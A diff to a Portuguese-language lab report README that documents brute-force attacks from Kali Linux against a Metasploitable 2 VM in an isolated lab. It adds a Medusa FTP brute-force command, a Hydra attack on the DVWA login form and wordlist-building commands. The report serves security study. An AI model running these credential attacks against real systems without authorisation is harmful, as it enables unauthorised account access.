@@ -15,11 +15,17 @@ Documentar os estudos e testes realizados em ambiente controlado sobre ataques d
 
 | Máquina (VM) | Função | Sistema Operacional | Endereço IP | Observações |
 | :--- | :--- | :--- | :--- | :--- |
-| **Kali Linux** | Máquina Atacante | Kali Linux | `[ex: 192.168.56.102]` | Ferramenta Medusa instalada |
+| **Kali Linux** | Máquina Atacante | Kali Linux | `[ex: 192.168.56.102]` | Ferramentas Medusa e Hydra instaladas |
 | **Metasploitable 2** | Máquina Alvo | Ubuntu (vulnerável) | `[ex: 192.168.56.101]` | Serviços FTP, SMB e DVWA |
 
 *(Opcional: adicione aqui um print da configuração de rede ou do `ifconfig`/`ip a`)*
 `![Configuração do Ambiente](images/ambiente.png)`
+
+
+Testar conectividade com o alvo (`ping.PNG`):
+```bash
+ping -c 3 192.168.56.101
+```
 
 ---
 
@@ -27,14 +33,13 @@ Documentar os estudos e testes realizados em ambiente controlado sobre ataques d
 
 ### 1. Serviço FTP
 - **O que é:** *(explique brevemente o que é o protocolo FTP e por que senhas fracas são um risco)*
+O FTP (File Transfer Protocol) é um protocolo de transferência de arquivos que não possui criptografia. O uso de senhas fracas em conjunto com o FTP é uma combinação muito vulnerável à ataques de força bruta e dicionário.
+
 - **O que foi observado:** *(descreva o que você testou/aprendeu na aula)*
+Para este ataque Primeiro verifiquei portas abertas e as versões dos serviços para 
+
 - **Evidência:** `![Teste FTP](images/ftp.png)`
 
-
-Testar conectividade com o alvo (`ping.PNG`):
-```bash
-ping -c 3 192.168.56.101
-```
 
 Verificar portas abertas e versões dos serviços (`verificando portas abertas.PNG`):
 ```bash
@@ -46,19 +51,36 @@ Criar wordlists para FTP (`Criando wordlists de usuários e senhas.PNG`):
 echo -e "admin\nmsfadmin\nmaria\njoao\nroot" > usuários.txt
 echo -e "123456\npassword\nmsfadmin\nadmin" > senhas.txt
 ```
+
 Ataque de força bruta no FTP com Medusa (`encontrando senhas.PNG`):
 ```bash
 medusa -h 192.168.56.101 -U usuários.txt -P senhas.txt -M ftp -t 10
 ```
+
 Conectar via FTP (`conexão ftp.PNG` / `Acesso ftp bem sucedido.PNG`):
 ```bash
 ftp 192.168.56.101
 ```
 
-### 2. Formulário Web (DVWA)
-- **O que é:** *(explique brevemente o que é o DVWA e como funciona a autenticação em formulários web)*
-- **O que foi observado:** *(descreva o que você testou/aprendeu)*
-- **Evidência:** `![Teste DVWA](images/dvwa.png)`
+## Formulário Web (DVWA)
+
+**O que é:** O DVWA (*Damn Vulnerable Web Application*) é uma aplicação web em PHP/MySQL feita com o objetivo de testar vulnerabilidades. A autenticação em formulários web funciona enviando os dados (usuário e senha) via requisição HTTP `POST` para o servidor validar.
+
+**O que foi observado:** Para esse ataque, reutilizei wordlists anteriormente criadas para o ataque de força bruta no FTP. Escolhi a ferramenta **Hydra** para automatizar as tentativas de login no formulário do DVWA, testando automaticamente várias combinações de usuários e senhas até encontrar uma válida (`admin` / `password`).
+
+**Evidência:**  
+![Teste DVWA](images/dvwa.png)
+
+### Wordlists
+```bash
+echo -e "admin\nmsfadmin\nmaria\njoao\nroot" > usuários.txt
+echo -e "123456\npassword\nmsfadmin\nadmin" > senhas.txt
+```
+
+### Automação de tentativas de login em formulário web (DVWA) com Hydra
+```bash
+hydra -L usuários.txt -P senhas.txt 192.168.56.101 http-post-form "/dvwa/login.php:username=^USER^&password=^PASS^&Login=Login:Login failed"
+```
 
 ### 3. Serviço SMB
 - **O que é:** *(explique brevemente o que é o SMB e o conceito de password spraying)*
